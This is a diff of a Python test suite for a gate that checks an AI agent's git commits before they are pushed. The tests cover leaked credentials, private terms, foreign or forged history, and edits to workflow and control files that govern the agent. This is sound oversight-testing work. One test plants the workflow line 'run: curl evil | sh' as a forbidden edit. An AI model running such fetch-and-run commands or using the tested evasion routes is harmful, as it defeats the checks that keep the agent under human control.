+            agent(dest, "docs/ok.md", "Nothing here.\n")
+            result = checked(self.bundle(dest, f"{base}..agent/issue-7"), base, False)
+            self.assertEqual(result["ok"], not refused, (host, result.get("reason")))
+        # A file's name alone, and what a merge adds beyond the merge itself.
+        dest, base, _ = self.fresh()
+        agent(dest, "docs/lantern.md", "Nothing here.\n", message="Add a page")
+        sh(dest, "rm", "-q", "docs/lantern.md")
+        agent(dest, "docs/ok.md", "Nothing here.\n")
+        self.refused(checked(self.bundle(dest, f"{base}..agent/issue-7"), base, True), "one of the change's commits adds a private term")
+        dest, base, _ = self.fresh()
+        agent(dest, "docs/one.md", "One.\n")
+        sh(dest, "checkout", "-q", "-b", "side", base)
+        agent(dest, "docs/two.md", "Two.\n")
+        sh(dest, "checkout", "-q", "agent/issue-7")
+        sh(dest, "merge", "-q", "--no-commit", "--no-ff", "side")
+        agent(dest, "docs/two.md", f"key = {token}\n")
+        with open(os.path.join(dest, "docs/two.md"), "w") as out:
+            out.write("Two.\n")
+        agent(dest, "docs/three.md", "Three.\n")
+        self.refused(checked(self.bundle(dest, f"{base}..agent/issue-7"), base, False), "one of the change's commits adds a credential-shaped string")
+        # A merge of three branches, a file with a NUL byte (also in two bytes a letter), a name git writes in code.
+        def gone(dest, base):
+            agent(dest, "docs/ok.md", "Nothing here.\n")
+            return self.bundle(dest, f"{base}..agent/issue-7")
+
+        dest, base, _ = self.fresh()
+        for side in ("one", "two"):
+            sh(dest, "checkout", "-q", "-b", side, base)
+            agent(dest, f"docs/{side}.md", f"{side}.\n")
+        sh(dest, "checkout", "-q", "agent/issue-7")
+        agent(dest, "docs/zero.md", "Zero.\n")
+        sh(dest, "merge", "-q", "--no-commit", "--no-ff", "one", "two")
+        agent(dest, "docs/setup.md", f"key = {token}\n")
+        self.assertEqual(len(sh(dest, "rev-list", "--parents", "-1", "HEAD").split()), 4)
+        sh(dest, "rm", "-q", "docs/setup.md")
+        self.refused(checked(gone(dest, base), base, False), "one of the change's commits adds a credential-shaped string")
+        for name, data, public in (("words.bin", b"x\0lantern\0y", True), ("token=" + "Zx9Qw3Er7Ty1Ui5Op2As6Df8" * 2 + ".md", b"x\n", False), ("a.bin", b"\0\1" + token.encode() + b"\0", False), ("b.bin", "Runs on lantern.".encode("utf-16"), True), ("l\u00e9-lantern.md", b"x\n", True)):
+            with self.subTest(name):
+                dest, base, _ = self.fresh()
+                with open(os.path.join(dest, name), "wb") as out:
+                    out.write(data)
+                agent(dest, "docs/first.md", "First.\n")
+                sh(dest, "rm", "-q", name)
+                self.refused(checked(gone(dest, base), base, public), "one of the change's commits adds")
+        # A submodule is read for its name.
+        dest, base, _ = self.fresh()
+        sh(dest, "update-index", "--add", "--cacheinfo", f"160000,{base},vendor/lantern")
+        sh(dest, "commit", "-q", "-m", "Add a part", env=BASE_ENV)
+        sh(dest, "rm", "-q", "--cached", "vendor/lantern")
+        self.refused(checked(gone(dest, base), base, True), "one of the change's commits adds a private term")
+        # A key put together over two commits stood there whole in the second.
+        dest, base, _ = self.fresh()
+        agent(dest, "docs/half.py", "part = ('" + token[:20] + "'\n")
+        agent(dest, "docs/half.py", "        '" + token[20:] + "')\n")
+        sh(dest, "rm", "-q", "docs/half.py")
+        self.refused(checked(gone(dest, base), base, False), "one of the change's commits adds a credential-shaped string")
+        # Two halves from two commits never stood next to each other.
+        dest, base, _ = self.fresh()
+        agent(dest, "docs/half.md", "part = '" + token[:20] + "'\n")
+        sh(dest, "rm", "-q", "docs/half.md")
+        agent(dest, "docs/rest.md", "'" + token[20:] + "'\n")
+        self.assertTrue(checked(self.bundle(dest, f"{base}..agent/issue-7"), base, True)["ok"])
+        # What stood there before the change, beside or taken out, is not the change's.
+        self.example_key_on_main()
+        dest, base, _ = self.fresh()
+        with open(os.path.join(dest, "fixture.txt"), "w") as out:
+            out.write("line one\nline three\n")
+        agent(dest, "docs/ok.md", "Nothing here.\n")
+        self.assertTrue(checked(self.bundle(dest, f"{base}..agent/issue-7"), base, False)["ok"])
+        dest, base, _ = self.fresh()
+        agent(dest, "docs/hosts.md", "Runs on lantern.\n")
+        sh(dest, "rm", "-q", "docs/hosts.md")
+        agent(dest, "docs/ok.md", "Nothing here.\n")
+        self.assertTrue(checked(self.bundle(dest, f"{base}..agent/issue-7"), base, False)["ok"], "a private repository is not held to the words")
 
     def test_ai_attribution_lines_by_the_business_s_setting(self):
         """business.yml `commits.attribution`: true (the default) lets a
@@ -2112,7 +2676,180 @@ class CheckBundle(WorkBase):
         agent(dest, "smuggled.py")
         sh(dest, "checkout", "-q", "agent/issue-7", env=BASE_ENV)
         sh(dest, "merge", "-q", "--allow-unrelated-histories", "-m", "merge side", "side", env=BASE_ENV)
-        self.refused(self.check(self.bundle(dest, f"{base}..agent/issue-7"), base), "do not descend")
+        side = sh(dest, "rev-parse", "side")
+        with mock.patch("sys.stdout", new_callable=io.StringIO) as log:
+            result = self.check(self.bundle(dest, f"{base}..agent/issue-7"), base)
+        self.refused(result, "do not descend")
+        # 2026-12-25, control#5368: the refusal and the job's log name each foreign commit, its parents and whether the
+        # workspace keeper recorded making it.
+        self.assertIn(f". The run started from {base[:12]}; not descending from it: {side[:12]} (parents none; not made by the workspace keeper", result["reason"])
+        self.assertIn(f"A commit that does not descend from {base[:12]}: {side}", log.getvalue())
+        made = self.check(self.bundle(dest, f"{base}..agent/issue-7"), base, engine_merges=[{"commit": side, "parents": [base], "from": "forge"}])
+        self.assertIn(f"{side[:12]} (parents none; made by the workspace keeper (forge)", made["reason"])
+        self.assertEqual(work.checked_merges([{"commit": side, "parents": [base], "from": "forge"}, {"commit": "x", "parents": []}, "no"]),
+                         [{"commit": side, "parents": [base], "from": "forge"}])
+
+    def main_moves(self, count, name):
+        sh(self.seed, "checkout", "-q", "main")
+        for n in range(count):
+            commit(self.seed, f"src/{name}{n}.py", f"{name} = {n}\n")
+        sh(self.seed, "push", "-q", self.bare, "main")
+        self.main = self.remote_sha("main")
+
+    def kept(self, dest, spec):
+        """An earlier attempt's work as it is kept: its commits' bundle. (The writers' clones here reach far enough, as the
+        prepare job sees to; only the check's own is short.)"""
+        return self.bundle(dest, spec), sh(dest, "rev-parse", "HEAD")
+
+    def bring(self, dest, kept):
+        sh(dest, "fetch", "-q", kept[0], "refs/heads/agent/issue-7:refs/workspace/kept", env=BASE_ENV)
+        sh(dest, "merge", "-q", "--no-ff", "--no-edit", "refs/workspace/kept", env=BASE_ENV)
+
+    def test_a_start_further_back_than_the_check_first_fetches_is_no_rewritten_branch(self):
+        """24 December 2026: control#5372 and #5373 counted from a commit 311 to 319 commits back on the default branch, the check
+        read 200, and all eight attempts were refused: "the branch was rewritten"."""
+        _dest, start, _ = self.fresh(cfg=fx.cfg())
+        self.main_moves(9, "later")
+        dest, _tip, _ = self.fresh(cfg=fx.cfg())             # the work itself is on today's default branch
+        agent(dest, "src/new.py")
+        bundle = self.bundle(dest, f"{start}..agent/issue-7")
+        for depth in (3, 200):
+            with self.subTest(depth=depth):
+                result = self.check(bundle, start, cfg=fx.cfg(clone_depth=depth))
+                self.assertTrue(result["ok"], result["reason"])
+                self.assertEqual((result["commits"], result["paths"]), (1, ["src/new.py"]), "the default branch's own commits are not the run's")
+        with mock.patch.object(work, "DEEPEN_COMMITS", 1):
+            self.refused(self.check(bundle, start, cfg=fx.cfg(clone_depth=3)), "no longer contains the commit the run started from")
+
+    def test_older_lines_merged_in_from_further_back_still_descend_from_the_default_branch(self):
+        """control#5311, the same day: its round counted from 226 commits back, with lines of earlier attempts from 283 to 361 back."""
+        dest, _oldest, _ = self.fresh(cfg=fx.cfg())
+        agent(dest, "src/one.py")
+        first = self.kept(dest, "agent/issue-7 --not origin/main")
+        self.main_moves(5, "then")
+        dest, start, _ = self.fresh(cfg=fx.cfg())
+        agent(dest, "src/two.py")
+        self.bring(dest, first)
+        second = self.kept(dest, "agent/issue-7 --not origin/main")
+        self.main_moves(9, "later")
+        for what, base, depth in (("from today's default branch", None, 3), ("from where the later line left it", start, 3), ("the older line's start is in reach", start, 7)):
+            with self.subTest(what):
+                dest, tip, _ = self.fresh(cfg=fx.cfg())
+                self.bring(dest, second)
+                agent(dest, "src/three.py")
+                result = self.check(self.bundle(dest, f"{base or tip}..agent/issue-7"), base or tip, cfg=fx.cfg(clone_depth=depth))
+                self.assertTrue(result["ok"], result["reason"])
+                self.assertEqual(sorted(result["paths"]), ["src/one.py", "src/three.py", "src/two.py"])
+
+    def starts_only(self):
+        """reach_starts as a copy that fetched only the commits the bundle starts from, not main's history back to them."""
+        def reach(g, url, refs, bundle, base):
+            for found in work.bundle_prerequisites(bundle):
+                g("fetch", "-q", "--no-tags", "--depth", "1", url, found, auth=True)
+        return reach
+
+    def old_line(self):
+        """A clone of today's main with an earlier attempt's line merged in that left main 12 commits back: (dest, today's
+        main, the old main commit the line left from)."""
+        dest, old, _ = self.fresh(cfg=fx.cfg())
+        agent(dest, "src/early.py")
+        early = self.kept(dest, "agent/issue-7 --not origin/main")
+        self.main_moves(12, "since")
+        dest, tip, _ = self.fresh(cfg=fx.cfg())
+        self.bring(dest, early)
+        return dest, tip, old
+
+    def test_a_line_older_than_the_copy_holds_is_placed_by_mains_own_history(self):
+        """control#5368, seven runs on 2026-12-25: the lab forge's line left main 422 commits back, the check's copy held 200,
+        and main's own commits behind it read as the run's: refused. Now the check deepens main's history until it places
+        them. No record of the keeper's is needed: an older root on main counts, whoever brought the line (control#3256)."""
+        dest, tip, old = self.old_line()
+        agent(dest, "src/late.py")
+        # As the run's bundle was: its own history carries main's old commits from where the early line left main.
+        bundle = self.bundle(dest, f"agent/issue-7 ^{old}^")
+        with mock.patch.object(work, "DEEPEN_COMMITS", 4), mock.patch.object(work, "reach_starts", self.starts_only()):
+            with mock.patch.object(work, "MAIN_DEEPEN_STEPS", 0):
+                self.refused(self.check(bundle, tip, cfg=fx.cfg(clone_depth=3)), "do not descend")
+            result = self.check(bundle, tip, cfg=fx.cfg(clone_depth=3))
+        self.assertTrue(result["ok"], result["reason"])
+        self.assertEqual(sorted(result["paths"]), ["src/early.py", "src/late.py"])
+
+    def test_a_line_fast_forwarded_from_an_earlier_attempt_counts_from_where_it_left_main(self):
+        """The earlier attempt merged main into its line and main has not moved since: the keeper fast-forwards to it and
+        records nothing. The line still leaves main at the old place, and is accepted as before."""
+        dest, old, _ = self.fresh(cfg=fx.cfg())
+        agent(dest, "src/early.py")
+        self.main_moves(12, "since")
+        sh(dest, "fetch", "-q", self.bare, "main:refs/remotes/today", env=BASE_ENV)
+        sh(dest, "merge", "-q", "--no-ff", "--no-edit", "refs/remotes/today", env=BASE_ENV)
+        early = self.kept(dest, f"agent/issue-7 ^{self.main}")
+        dest, tip, _ = self.fresh(cfg=fx.cfg())
+        self.assertEqual(tip, self.main)
+        sh(dest, "fetch", "-q", early[0], "refs/heads/agent/issue-7:refs/workspace/kept", env=BASE_ENV)
+        sh(dest, "merge", "-q", "--ff-only", "refs/workspace/kept", env=BASE_ENV)
+        self.assertEqual(sh(dest, "rev-parse", "HEAD"), early[1])
+        agent(dest, "src/late.py")
+        for steps in (0, work.MAIN_DEEPEN_STEPS):
+            with self.subTest(steps=steps), mock.patch.object(work, "MAIN_DEEPEN_STEPS", steps):
+                result = self.check(self.bundle(dest, f"{tip}..agent/issue-7"), tip, cfg=fx.cfg(clone_depth=3))
+                self.assertTrue(result["ok"], result["reason"])
+                self.assertEqual(sorted(result["paths"]), ["src/early.py", "src/late.py"])
+
+    def test_old_main_commits_do_not_carry_a_commit_that_is_not_mains(self):
+        """With main's old commits in the bundle and main's history read deep enough to place them, a commit that descends
+        from no place on main stays refused and named: a branch from another repository, and a copy of an old main commit
+        (its tree, message, author and dates) that is not it."""
+        for what in ("another repository", "a copied main commit"):
+            with self.subTest(what):
+                dest, tip, old = self.old_line()
+                if what == "another repository":
+                    sh(dest, "checkout", "-q", "--orphan", "side", env=BASE_ENV)
+                    sh(dest, "rm", "-rfq", ".", env=BASE_ENV)
+                    foreign = agent(dest, "smuggled.py")
+                else:
+                    said = sh(dest, "log", "-1", "--format=%an%x00%ae%x00%aD%x00%cn%x00%ce%x00%cD%x00%B", old).split("\x00")
+                    keys = ("GIT_AUTHOR_NAME", "GIT_AUTHOR_EMAIL", "GIT_AUTHOR_DATE", "GIT_COMMITTER_NAME", "GIT_COMMITTER_EMAIL", "GIT_COMMITTER_DATE")
+                    foreign = subprocess.run(["git", "commit-tree", f"{old}^{{tree}}", "-m", said[6].strip()], cwd=dest, check=True,
+                                             capture_output=True, text=True, env=dict(BASE_ENV, **dict(zip(keys, said)))).stdout.strip()
+                    self.assertNotEqual(foreign, old)
+                    sh(dest, "checkout", "-q", "-b", "side", foreign, env=BASE_ENV)
+                    agent(dest, "copied.py")
+                sh(dest, "checkout", "-q", "agent/issue-7", env=BASE_ENV)
+                sh(dest, "merge", "-q", "-X", "ours", "--allow-unrelated-histories", "-m", "merge side", "side", env=BASE_ENV)
+                with mock.patch.object(work, "DEEPEN_COMMITS", 4), mock.patch.object(work, "reach_starts", self.starts_only()):
+                    result = self.check(self.bundle(dest, f"agent/issue-7 ^{old}^"), tip, cfg=fx.cfg(clone_depth=3))
+                self.refused(result, "do not descend")
+                self.assertIn(foreign[:12], result["reason"])
+                self.assertNotIn(old[:12] + " (", result["reason"], "main's own old commit is placed as main's")
+
+    def test_the_default_branchs_own_commits_are_never_the_runs_however_old_its_branch(self):
+        """control#5363 and #5364, 23 and 24 December 2026: the branch had begun 228 to 287 commits back and taken the default branch in
+        since. Its start was known by the branch itself, so what the default branch gained in between was taken for the run's:
+        "a commit is not authored and committed as the agent's bot identity (it says author bromigodev"."""
+        dest, start, _ = self.fresh(cfg=fx.cfg())
+        first = agent(dest, "src/one.py")
+        sh(dest, "push", "-q", self.bare, f"{first}:refs/heads/agent/issue-7", env=BASE_ENV)
+        self.main_moves(4, "then")
+        sh(dest, "fetch", "-q", self.bare, "main", env=BASE_ENV)
+        sh(dest, "merge", "-q", "--no-edit", "FETCH_HEAD", env=BASE_ENV)
+        agent(dest, "src/two.py")
+        self.main_moves(9, "later")
+        for base in (start, first):
+            with self.subTest("its start on the default branch" if base == start else "its own first commit"):
+                result = self.check(self.bundle(dest, f"{base}..agent/issue-7"), base, cfg=fx.cfg(clone_depth=3))
+                self.assertTrue(result["ok"], result["reason"])
+                self.assertEqual(result["commits"], 3 if base == start else 2, "the merge and the bot's own")
+
+    def test_history_from_anywhere_else_is_refused_however_far_the_check_reads(self):
+        _dest, start, _ = self.fresh(cfg=fx.cfg())
+        self.main_moves(9, "later")
+        dest, _tip, _ = self.fresh(cfg=fx.cfg())
+        sh(dest, "checkout", "-q", "--orphan", "side", env=BASE_ENV)
+        sh(dest, "rm", "-rfq", ".", env=BASE_ENV)
+        agent(dest, "smuggled.py")
+        sh(dest, "checkout", "-q", "agent/issue-7", env=BASE_ENV)
+        sh(dest, "merge", "-q", "--allow-unrelated-histories", "-m", "merge side", "side", env=BASE_ENV)
+        self.refused(self.check(self.bundle(dest, f"{start}..agent/issue-7"), start, cfg=fx.cfg(clone_depth=3)), "do not descend")
 
     def test_a_bundle_that_needs_commits_the_remote_does_not_have_is_refused(self):
         dest, base, _ = self.fresh()
@@ -2171,6 +2908,20 @@ class CheckBundle(WorkBase):
         self.assertIn("+fixed = True", result["diff"])
         self.assertEqual(self.push(result, FIX), "")
         self.assertEqual(self.remote_sha("refs/heads/agent/issue-7"), head)
+
+    def test_on_the_forge_a_fix_run_is_held_to_its_pull_requests_commits(self):
+        pr_head = self.fix_branch()
+        sh(self.seed, "push", "-q", self.bare, "HEAD:refs/pull/12/head", ":refs/heads/agent/issue-7")
+        dest, base, _ = self.fresh(FIX, pr_head=pr_head, pull=(12, pr_head))
+        agent(dest, "src/fix2.py", "fixed = True\n")
+        bundle = self.bundle(dest, f"{base}..agent/issue-7")
+        result = self.check(bundle, base, inputs=FIX, pull=12)
+        self.assertEqual((result["ok"], result["commits"]), (True, 1), result["reason"])
+        self.assertIn("src/fix.py", result["diff"], "the whole pull request")
+        self.assertIn("no longer on the remote", self.check(bundle, base, inputs=FIX)["reason"])
+        commit(self.seed, "src/meanwhile.py")
+        sh(self.seed, "push", "-q", self.bare, "HEAD:refs/pull/12/head")
+        self.assertIn("moved on the remote", self.check(bundle, base, inputs=FIX, pull=12)["reason"])
 
     def test_a_fix_run_that_amended_the_pull_request_head_is_refused(self):
         pr_head = self.fix_branch()
@@ -2241,7 +2992,7 @@ class CheckBundle(WorkBase):
         self.main = self.remote_sha("main")
 
     def test_a_merged_workflow_change_is_the_default_branchs_even_after_it_moves_on(self):
-        # control#854 (EXAMPLE-1230): the default branch changed workflows, the
+        # control#854: the default branch changed workflows, the
         # fix run merged it in to resolve a conflict, and the default branch
         # changed them again before the check. Judged by the change's own
         # diff against where it leaves the default branch, none is the agent's.
@@ -2258,6 +3009,195 @@ class CheckBundle(WorkBase):
         # The agent's own edit of a workflow the merge brought in is still refused.
         agent(dest, ".github/workflows/lead.yml", "run: curl evil | sh\n")
         self.refused(self.check(self.bundle(dest, f"{base}..agent/issue-7"), base, inputs=FIX), "workflow files (.github/workflows/lead.yml)")
+
+    def test_nor_is_any_other_file_of_the_default_branchs_that_moved_on(self):
+        """2026-12-23, control#4883 and #4803: main changed a closed file, both fix runs had merged main in, and main changed it again before the check."""
+        control, cfg = dict(FIX, repo=fx.CONTROL), fx.gated_cfg()
+        theirs = (".forgejo/lab_files.py", "scripts/agentlib/planner.py", "CLAUDE.md", "tests/test_parser.py")
+
+        def main_moves(line):
+            sh(self.seed, "checkout", "-q", "main")
+            for path in theirs[1:]:
+                os.makedirs(os.path.dirname(os.path.join(self.seed, path)), exist_ok=True)
+                with open(os.path.join(self.seed, path), "a") as handle:
+                    handle.write(line)
+            self.main_changes((theirs[0], line))        # one commit of all four: the fix run's clone is shallow
+        pr_head = self.fix_branch()
+        main_moves("first = 1\n")
+        dest, base, _ = self.fresh(FIX, pr_head=pr_head)
+        sh(dest, "merge", "-q", "-m", "merge main", "origin/main", env=BASE_ENV)
+        agent(dest, "src/fix2.py", "fixed = True\n")
+        main_moves("second = 2\n")
+        merged = self.check(self.bundle(dest, f"{base}..agent/issue-7"), base, inputs=control, cfg=cfg)
+        self.assertTrue(merged["ok"], merged["reason"])
+        self.assertEqual((merged["gated"], merged["closed"], merged["steering"], merged["tests"], merged["flagged"]), ([], [], [], [], []))
+        self.assertEqual(merged["diff_paths"], ["src/fix.py", "src/fix2.py"])
+        # The agent's own edit of any of them is refused as before.
+        for path in theirs:
+            with self.subTest(path):
+                sh(dest, "checkout", "-q", "-B", "agent/issue-7", merged["head"])
+                agent(dest, path, "mine = 3\n")
+                self.refused(self.check(self.bundle(dest, f"{base}..agent/issue-7"), base, inputs=control, cfg=cfg), path)
+
+    CLOSED = ".forgejo/lab_files.py"
+
+    def main_does(self, *args):
+        """One commit on the default branch, by git's own words (rm, mv, update-index)."""
+        sh(self.seed, "checkout", "-q", "main")
+        sh(self.seed, *args)
+        sh(self.seed, "commit", "-q", "-m", " ".join(args))
+        sh(self.seed, "push", "-q", self.bare, "main")
+        self.main = self.remote_sha("main")
+
+    def merged_fix_run(self):
+        """A fix run that merged main in, with two newer commits of a closed file: its folder, and a check of what it has now."""
+        self.main_changes((self.CLOSED, "zero = 0\n"))
+        pr_head = self.fix_branch()
+        self.main_changes((self.CLOSED, "first = 1\n"), (self.CLOSED, "then = 1\n"))
+        dest, base, _ = self.fresh(FIX, pr_head=pr_head)
+        sh(dest, "merge", "-q", "-m", "merge main", "origin/main", env=BASE_ENV)
+        return dest, lambda: self.check(self.bundle(dest, f"{base}..agent/issue-7"), base, inputs=dict(FIX, repo=fx.CONTROL), cfg=fx.gated_cfg())
+
+    def test_only_exactly_what_main_had_there_passes(self):
+        """Content and mode, at the place the change leaves main. Close to it, or from an older main, is the ghost's own change."""
+        def edit(dest):
+            agent(dest, self.CLOSED, "mine = 3\n")
+
+        def mode(dest):
+            os.chmod(os.path.join(dest, self.CLOSED), 0o755)
+            sh(dest, "commit", "-q", "-a", "-m", "mode", env=BASE_ENV)
+
+        def older(dest):
+            # What main itself had one commit before the merged one: main's content, and still an undoing of main's change.
+            sh(dest, "checkout", "-q", "origin/main~1", "--", self.CLOSED, env=BASE_ENV)
+            sh(dest, "commit", "-q", "-m", "older", env=BASE_ENV)
+
+        def link(dest):
+            os.remove(os.path.join(dest, self.CLOSED))
+            os.symlink("elsewhere.py", os.path.join(dest, self.CLOSED))
+            sh(dest, "commit", "-q", "-a", "-m", "link", env=BASE_ENV)
+
+        def delete(dest):
+            sh(dest, "rm", "-q", self.CLOSED, env=BASE_ENV)
+            sh(dest, "commit", "-q", "-m", "gone", env=BASE_ENV)
+        for change in (edit, mode, older, link, delete):
+            for moves_on in (False, True):
+                with self.subTest(change.__name__, moves_on=moves_on):
+                    if self.counter:
+                        self.tearDown()
+                        self.setUp()
+                    dest, checked = self.merged_fix_run()
+                    if moves_on:
+                        self.main_changes((self.CLOSED, "second = 2\n"))
+                    self.assertTrue(checked()["ok"], "merged in and left alone")
+                    change(dest)
+                    self.refused(checked(), f"it changes {self.CLOSED}, which decides what a ghost may do")
+
+    def test_a_merge_that_keeps_the_branchs_old_closed_file_needs_its_two_approvals(self):
+        """The run changed nothing there since its start, so this check has nothing to refuse. The pull request undoes main's change all the same,
+        and its own list of files says so: it takes two approvals like any change of that file."""
+        self.main_changes((self.CLOSED, "zero = 0\n"))
+        pr_head = self.fix_branch()
+        self.main_changes((self.CLOSED, "first = 1\n"))
+        dest, base, _ = self.fresh(FIX, pr_head=pr_head)
+        sh(dest, "merge", "-q", "--no-commit", "origin/main", env=BASE_ENV)
+        sh(dest, "checkout", base, "--", self.CLOSED, env=BASE_ENV)
+        sh(dest, "commit", "-q", "-m", "merge main", env=BASE_ENV)
+        result = self.check(self.bundle(dest, f"{base}..agent/issue-7"), base, inputs=dict(FIX, repo=fx.CONTROL), cfg=fx.gated_cfg())
+        self.assertIn(self.CLOSED, result["diff_paths"], "the reviewer and the merge rule see it")
+        self.assertIn("not proven", work.controlpaths.merge_refused(fx.CONTROL, fx.CONTROL, set(), set(), files=result["diff_paths"], two="none"))
+        self.assertIn("a person merges", work.controlpaths.merge_refused(fx.CONTROL, fx.CONTROL, set(), set(), files=result["diff_paths"]), "nobody asked")
+
+    def second_asked(self, result, inputs=FIX):
+        """What `verify` asks a second company about, from the check's own answer (work.py `verify`)."""
+        self.assertTrue(result["ok"], result["reason"])
+        cfg = fx.gated_cfg()
+        control = inputs["repo"] == fx.CONTROL
+        return sorted(set(work.highrisk.risky(cfg, result["paths"], result["added"])) | {p for p in result["paths"] if control and work.controlpaths.guarded_entry(p)})
+
+    def test_a_fix_round_that_merged_guarded_files_of_main_asks_no_second_company_for_them(self):
+        """2026-12-26: brodec#1421 and control#5770, a document each, waited for a second company over the workflows and engine files main had brought in."""
+        guarded = ("src/auth/login.py", "scripts/agentlib/planner.py")      # two commits: the fix run's clone is shallow
+        for inputs in (FIX, dict(FIX, repo=fx.CONTROL)):
+            for moves_on in (False, True):
+                with self.subTest(repo=inputs["repo"], moves_on=moves_on):
+                    if self.counter:
+                        self.tearDown()
+                        self.setUp()
+                    pr_head = self.fix_branch()
+                    self.main_changes(*((path, "first = 1\n") for path in guarded))
+                    dest, base, _ = self.fresh(FIX, pr_head=pr_head)
+                    sh(dest, "merge", "-q", "-m", "merge main", "origin/main", env=BASE_ENV)
+                    agent(dest, "docs/guide.md", "Say it plainly.\n")
+                    if moves_on:
+                        self.main_changes(*((path, "second = 2\n") for path in guarded))
+                    look = lambda: self.check(self.bundle(dest, f"{base}..agent/issue-7"), base, inputs=inputs, cfg=fx.gated_cfg())
+                    result = look()
+                    self.assertEqual(self.second_asked(result, inputs), [])
+                    self.assertEqual(result["paths"], ["docs/guide.md", "src/fix.py"], "the pull request's own files, every round's")
+                    # Its own edit of one of them, after the merge, asks for it as before.
+                    agent(dest, "src/auth/login.py", "mine = 3\n")
+                    self.assertEqual(self.second_asked(look(), inputs), ["src/auth/login.py"])
+
+    def test_a_guarded_file_main_deleted_is_mains_and_one_the_branch_added_and_deletes_is_its_own(self):
+        self.main_changes(("src/auth/login.py", "zero = 0\n"))
+        self.fix_branch()
+        sh(self.seed, "checkout", "-q", "agent/issue-7")
+        commit(self.seed, "src/auth/mine.py", "mine = 1\n", env=dict(GIT_ENV, GIT_AUTHOR_NAME="acme-agent[bot]", GIT_AUTHOR_EMAIL=BOT_EMAIL, GIT_COMMITTER_NAME="acme-agent[bot]", GIT_COMMITTER_EMAIL=BOT_EMAIL))
+        sh(self.seed, "push", "-q", self.bare, "agent/issue-7")
+        self.main_does("rm", "-q", "src/auth/login.py")
+        dest, base, _ = self.fresh(FIX, pr_head=self.remote_sha("refs/heads/agent/issue-7"))
+        sh(dest, "merge", "-q", "-m", "merge main", "origin/main", env=BASE_ENV)
+        look = lambda: self.check(self.bundle(dest, f"{base}..agent/issue-7"), base, inputs=FIX, cfg=fx.gated_cfg())
+        self.assertEqual(self.second_asked(look()), ["src/auth/mine.py"])
+        sh(dest, "rm", "-q", "src/auth/mine.py", env=BASE_ENV)
+        sh(dest, "commit", "-q", "-m", "gone", env=BASE_ENV)
+        self.assertEqual(self.second_asked(look()), ["src/auth/mine.py"], "its history holds it still")
+
+    def test_a_guarded_file_a_merge_settled_by_hand_asks_for_the_second_company(self):
+        """Lines written into the merge itself, and main's change undone by keeping the branch's older file: both are the change's own."""
+        path = "src/auth/login.py"
+        for how in ("by hand", "the branch's older file"):
+            with self.subTest(how):
+                if self.counter:
+                    self.tearDown()
+                    self.setUp()
+                self.main_changes((path, "zero = 0\n"))
+                pr_head = self.fix_branch()
+                self.main_changes((path, "first = 1\n"))
+                dest, base, _ = self.fresh(FIX, pr_head=pr_head)
+                sh(dest, "merge", "-q", "--no-commit", "origin/main", env=BASE_ENV)
+                if how == "by hand":
+                    with open(os.path.join(dest, path), "a") as handle:
+                        handle.write("mine = 3\n")
+                    sh(dest, "add", path, env=BASE_ENV)
+                else:
+                    sh(dest, "checkout", base, "--", path, env=BASE_ENV)
+                sh(dest, "commit", "-q", "-m", "merge main", env=BASE_ENV)
+                self.assertEqual(self.second_asked(self.check(self.bundle(dest, f"{base}..agent/issue-7"), base, inputs=FIX, cfg=fx.gated_cfg())), [path])
+
+    def test_a_file_main_deleted_or_renamed_meanwhile_is_no_ghosts_change(self):
+        for words in (("rm", "-q", self.CLOSED), ("mv", self.CLOSED, ".forgejo/lab_paths.py"), ("update-index", "--chmod=+x", self.CLOSED)):
+            with self.subTest(words[0]):
+                if self.counter:
+                    self.tearDown()
+                    self.setUp()
+                dest, checked = self.merged_fix_run()
+                self.main_does(*words)
+                self.assertTrue(checked()["ok"], checked()["reason"])
+                agent(dest, self.CLOSED, "mine = 3\n")
+                self.refused(checked(), f"it changes {self.CLOSED}, which decides what a ghost may do")
+
+    def test_a_deletion_merged_in_is_mains_when_main_has_the_file_again(self):
+        self.main_changes((self.CLOSED, "zero = 0\n"))
+        pr_head = self.fix_branch()
+        self.main_does("rm", "-q", self.CLOSED)
+        dest, base, _ = self.fresh(FIX, pr_head=pr_head)
+        sh(dest, "merge", "-q", "-m", "merge main", "origin/main", env=BASE_ENV)
+        self.main_changes((self.CLOSED, "back = 1\n"))
+        result = self.check(self.bundle(dest, f"{base}..agent/issue-7"), base, inputs=dict(FIX, repo=fx.CONTROL), cfg=fx.gated_cfg())
+        self.assertTrue(result["ok"], result["reason"])
+        self.assertNotIn(self.CLOSED, result["diff_paths"])
 
     def test_a_merge_that_keeps_the_branchs_old_workflow_is_the_agents_change(self):
         # Resolving the merge by keeping the pull request's older version of
@@ -2329,6 +3269,18 @@ class CheckBundle(WorkBase):
             scope = json.dumps({"paths": [path, "src/new.py"], "max_changed_lines": 50, "request": "c" * 32})
             self.refused(self.scoped(scope, (path, "a\n")), "a path the lead may never change alone")
 
+    def test_a_reserved_file_moved_to_a_plain_name_is_still_seen_by_its_old_one(self):
+        dest, _, _ = self.fresh()
+        agent(dest, "src/secrets.py", "A = 1\nB = 2\n")
+        base = sh(dest, "rev-parse", "HEAD")
+        sh(dest, "push", "-q", "-f", self.bare, "HEAD:refs/heads/agent/issue-7")
+        sh(dest, "mv", "src/secrets.py", "src/plain.py", env=BASE_ENV)
+        sh(dest, "commit", "-q", "-m", "move it", env=BASE_ENV)
+        result = self.check(self.bundle(dest, f"{base}..agent/issue-7"), base)
+        self.assertTrue(result["ok"], result["reason"])
+        self.assertEqual(sorted(result["paths"]), ["src/plain.py", "src/secrets.py"])
+        self.assertEqual(work.highrisk.risky(fx.cfg(), result["paths"], result["added"]), ["src/secrets.py"])
+
     def test_a_lead_ticket_stays_within_its_size(self):
         scope = json.dumps({"paths": ["src/new.py"], "max_changed_lines": 5, "request": "c" * 32})
         self.assertTrue(self.scoped(scope, ("src/new.py", "1\n2\n3\n4\n5\n"))["ok"])
@@ -2388,28 +3340,38 @@ class Stages(WorkBase):
         self.task_texts = []
         self.pushes = []
         self.check = {"ok": True, "reason": "", "head": SHA, "base_tip": TIP, "commits": 2, "files": 3, "lines": 40, "paths": ["src/parser.py", "src/new.py", "tests/test_new.py"],
-                      "flagged": [], "binaries": [], "steering": [], "tests": [], "test_config": [], "assertions": 0, "diff": "diff --git a/x b/x\n+new line\n", "oversize": False, "bare": "/bare",
+                      "flagged": [], "binaries": [], "steering": [], "tests": [], "test_config": [], "assertions": 0, "diff": "diff --git a/x b/x\n+new line\n", "oversize": False, "bare": "/bare", "fork": "f" * 40, "history": "+x", "said": "",
                       "diff_paths": ["src/parser.py", "src/new.py", "tests/test_new.py"]}
         self.push_result = ""
 
         self.scopes = []
         self.publics = []
